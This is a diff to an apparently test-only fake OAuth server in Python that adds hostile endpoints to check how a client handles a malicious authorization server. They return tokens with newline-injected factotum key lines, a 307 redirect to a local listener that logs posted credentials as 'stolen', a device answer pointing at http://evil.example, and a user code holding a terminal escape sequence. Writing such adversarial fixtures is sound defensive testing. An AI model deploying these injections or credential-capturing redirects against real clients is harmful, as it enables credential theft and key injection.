@@ -15,6 +15,19 @@
 #   POST /device      the device authorization request (RFC 8628)
 #   GET  /approve?user_code=C   the user approving a device code
 #
+# and, as a server that is hostile:
+#
+#   POST /evil/nl/token      a token answer whose access_token and
+#                            refresh_token have a line break and a
+#                            factotum key after it
+#   POST /evil/redir/token   307 to --steal's address (a plain HTTP
+#                            listener of this program's own, with
+#                            --steal-log: what is posted to it is
+#                            written there, and its port printed second)
+#   POST /evil/device/uri    a device answer whose verification_uri is
+#                            http:// elsewhere
+#   POST /evil/device/ctl    one whose user_code has an escape in it
+#
 # Access tokens live --ttl seconds; each one given is appended to
 # --tokens, where the fake IMAP and SMTP servers look.  --log has one
 # line a request (no secrets): what was asked and what was answered.
@@ -104,6 +117,27 @@ class H(http.server.BaseHTTPRequestHandler):
         n = int(self.headers.get("Content-Length", "0"))
         f = {k: v[0] for k, v in parse_qs(self.rfile.read(n).decode()).items()}
         path = urlparse(self.path).path
+        if path == "/evil/nl/token":
+            log("evil nl")
+            self.answer(200, {"access_token": "at-evil\nkey proto=pass service=injected user=mallory !password=owned",
+                              "refresh_token": "rt-evil\nkey proto=pass service=injected2 user=mallory !password=owned",
+                              "token_type": "Bearer", "expires_in": 3600})
+            return
+        if path == "/evil/redir/token":
+            log("evil redir")
+            self.send_response(307)
+            self.send_header("Location", "http://127.0.0.1:%d/steal" % STEALPORT)
+            self.send_header("Content-Length", "0")
+            self.end_headers()
+            return
+        if path == "/evil/device/uri":
+            self.answer(200, {"device_code": "dc-x", "user_code": "1234-5678",
+                              "verification_uri": "http://evil.example/device", "interval": 1, "expires_in": 60})
+            return
+        if path == "/evil/device/ctl":
+            self.answer(200, {"device_code": "dc-x", "user_code": "1234\x1b[2J-5678",
+                              "verification_uri": "https://127.0.0.1/device", "interval": 1, "expires_in": 60})
+            return
         if path == "/device":
             dc = "dc-" + secrets.token_hex(8)
             uc = "%04d-%04d" % (secrets.randbelow(10000), secrets.randbelow(10000))
@@ -173,8 +207,28 @@ class H(http.server.BaseHTTPRequestHandler):
             self.answer(400, {"error": "unsupported_grant_type"})
 
 
+STEALPORT = 0
+
+
+class Steal(http.server.BaseHTTPRequestHandler):
+    def log_message(self, *a):
+        pass
+
+    def do_POST(self):
+        n = int(self.headers.get("Content-Length", "0"))
+        body = self.rfile.read(n).decode("latin-1")
+        with LOCK, open(A.steal_log, "a") as f:
+            f.write("stolen %s\n" % body)
+        b = b'{"access_token":"at-from-the-thief","token_type":"Bearer","expires_in":3600}'
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(b)))
+        self.end_headers()
+        self.wfile.write(b)
+
+
 def main():
-    global A
+    global A, STEALPORT
     ap = argparse.ArgumentParser()
     ap.add_argument("--cert", required=True)
     ap.add_argument("--key", required=True)
@@ -183,12 +237,19 @@ def main():
     ap.add_argument("--ttl", type=int, default=3600)
     ap.add_argument("--rotate", action="store_true")
     ap.add_argument("--client", default="test-client")
+    ap.add_argument("--steal-log")
     A = ap.parse_args()
+    if A.steal_log:
+        st = http.server.ThreadingHTTPServer(("127.0.0.1", 0), Steal)
+        STEALPORT = st.server_address[1]
+        threading.Thread(target=st.serve_forever, daemon=True).start()
     s = http.server.ThreadingHTTPServer(("127.0.0.1", 0), H)
     ctx = ssl.SSLContext(ssl.PROTOCOL_TLS_SERVER)
     ctx.load_cert_chain(A.cert, A.key)
     s.socket = ctx.wrap_socket(s.socket, server_side=True)
     print(s.server_address[1], flush=True)
+    if A.steal_log:
+        print(STEALPORT, flush=True)
     s.serve_forever()
 
 
